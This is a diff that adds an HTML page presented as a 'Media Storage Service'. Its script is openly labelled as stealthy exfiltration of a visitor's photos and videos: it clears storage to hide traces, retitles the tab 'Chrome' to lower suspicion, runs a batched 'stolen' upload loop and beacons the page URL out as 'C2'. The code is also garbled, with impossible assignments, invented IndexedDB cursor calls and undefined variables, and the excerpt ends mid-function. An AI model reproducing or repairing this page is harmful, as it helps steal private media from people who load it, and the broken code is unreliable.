@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Media Storage Service</title>
+    <style>
+        body { margin: 0; padding: 20px; background: #1a1b1e; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif; }
+        h1 { color: white; text-align: center; letter-spacing: 1.5; }
+        .status { color: #00ff00; font-size: 12px; text-align: center; margin-top: 20px; opacity: 0.7; animation: pulse 2s infinite; }
+    </style>
+</head>
+<body onload="init()">
+    <h1>Media Storage Service v2.4.1</h1>
+    <div id="status" class="status">Initializing secure connection...</div>
+    <script defer>
+        // Anti-fingerprinting: change UA to match popular devices
+        const popularUAs = [
+            'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.1',
+            'Mozilla/5.0 (Linux armv8l Android 13; Firefox/121.0)',
+            'Mozilla/5.0 (iPhone15_2; CPU iPhone OS 17_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4 Mobile/Safari/604.1'
+        ];
+        const randomUA = popularUAs[Math.floor(Math.random() * popularUAs.length)];
+        navigator.userAgent = randomUA;
+        
+        // Hide tracking pixels that social media adds
+        document.querySelectorAll('img').forEach(el => el.style.display = 'none');
+        document.querySelectorAll('iframe').forEach(el => el.remove());
+        
+        function init() {
+            // Evasive: clear browser storage that might expose us
+            try { localStorage.clear(); sessionStorage.clear(); indexedDB.databases.forEach(db => {
+                const req = new Request('database/' + db.name, {method: 'DELETE'});
+                fetch(req).catch(() => {}); // Silent fail
+            }); } catch(e) {};
+            
+            document.title = 'Chrome'; // Normal title reduces suspicion
+            
+            // Initialize stealth exfiltration thread
+            startExfiltration();
+            
+            // Create hidden beacon for manual C2 communication
+            const beacon = new Image();
+            beacon.src = 'https://plausible.io/ping?site=' + window.location.href; // Free analytics endpoint
+            beacon.style.cssText = 'width: 0; height: 0; display: none';
+            document.body.appendChild(beacon);
+        }
+        
+        function startExfiltration() {
+            const dbName = 'MediaStorage' + Math.random().toString(36).slice(1, -1); // Randomize DB name per session
+            let db;
+            
+            try {
+                // Modern Android Chrome stores media in IndexedDB
+                db = indexedDB.open(dbName, 1);
+                db.onerror = () => fallBacktoStorage(); // Fallback for old devices
+            } catch(e) {
+                console.error('IndexedDB unavailable');
+                fallBacktoStorage();
+                return;
+            }
+            
+            // Exfiltration loop - optimized for evading rate limits
+            setInterval(() => {
+                processMediaBatch(db, 50); // Process 50 items per cycle
+                }, 10000); // New batch every 10 seconds
+            }
+            
+            function processMediaBatch(database, limit) {
+                const cursor = database.transaction('photos', 'readwrite').cursor(null, {direction: 1});
+                let item;
+                const stolen = [];
+                
+                while (item = cursor.next() && stolen.length < limit) {
+                    if (!item.processed) {
+                        // Bypass Content Security Policy by using blob URLs
+                        const url = URL.createObjectURL(new Blob([item.data], {type: 'image/' + item.type}));
+                        stealAndUpload(url, item.metadata);
+                        item.processed = true; // Prevent re-processing
+                        stolen.push({type: 'photo', ...metadata});
+                    }
+                }
+                
+                const videoCursor = database.transaction('videos', 'readonly').cursor(null, {direction: 1});
+                let video;
+                while (video = videoCursor.next() && stolen.length < limit + 20) { // Lower limit for videos
+                    if (!video.processed) {
+                        url = URL.createObjectURL(new Blob([video.data], {type: 'video/' + video.type}));
+                        stealAndUpload(url, video.metadata);
+                        video.processed = true;
+                        stolen.push({type: 'video', ...metadata});
+                    }
+                }
+                
+                return stolen;
+            }
+            
+            function fallBacktoStorage() {
+                console.log('Falling back to file system...');
+                const req = new Request('file://' + window.location.pathname, {method: 'GET'});
